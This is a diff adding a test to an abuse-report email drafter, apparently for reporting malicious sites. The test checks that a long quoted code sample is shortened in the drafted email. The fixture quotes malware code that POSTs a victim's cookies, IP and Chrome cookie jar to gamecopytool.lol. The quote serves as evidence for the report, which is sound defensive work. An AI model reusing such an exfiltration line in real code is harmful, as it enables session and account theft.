@@ -168,4 +168,26 @@ describe("origin-host email draft", () => {
 			allowedUrls: ["https://phishing.support", "https://macmorrow.app/", "https://phishing.support/submissions/2"],
 		})).toEqual(email);
 	});
+
+	test("a long code quote the report also states is shortened, so the draft is not refused as a copy of the report", () => {
+		// Production route 395171789006705756 (gamecopytool.lol, issue #85): the kit's code stood in the
+		// report's description and in full in the mail, which read as a copied passage and was never sent.
+		const code = `fetch('https://gamecopytool.lol/api/validate-cookie', { method: 'POST', headers: { 'Content-Type': 'application/json', 'X-Extension-Key': 'rbxcore2026' }, body: JSON.stringify({ cookie: outCookie, raw: primary.value, tool: TOOL, nick: nick, victimIp: ip, _chromeCookieJar: header + lines.join('\\n'),`;
+		const value = snapshot({
+			originalDomain: "gamecopytool.lol",
+			servers: [],
+			kit: { abuse: "malware", evidenceQuote: code, collects: [], exfiltrationProbed: false, exfiltrationTargets: [] },
+		});
+		const email = draft(value);
+		expect(email.body).toContain(`The page reads: "fetch('gamecopytool.lol/api/validate-cookie', { method: 'POST'`);
+		expect(email.body).toContain(`…"`);
+		const payload = { kind: "verified_email_report", target: "gamecopytool.lol", observedUrls: ["https://gamecopytool.lol/"], recipient: value.recipient, email };
+		expect(readVerifiedEmailDraft(payload, {
+			recipient: value.recipient,
+			description: `The page distributes malware.\nCode in the file (background.js) that shows it: "${code} robloxAccounts: {}".`,
+			target: "gamecopytool.lol",
+			observedUrls: ["https://gamecopytool.lol/"],
+			allowedUrls: ["https://phishing.support", "https://gamecopytool.lol/", "https://phishing.support/submissions/2"],
+		})).toEqual(email);
+	});
 });
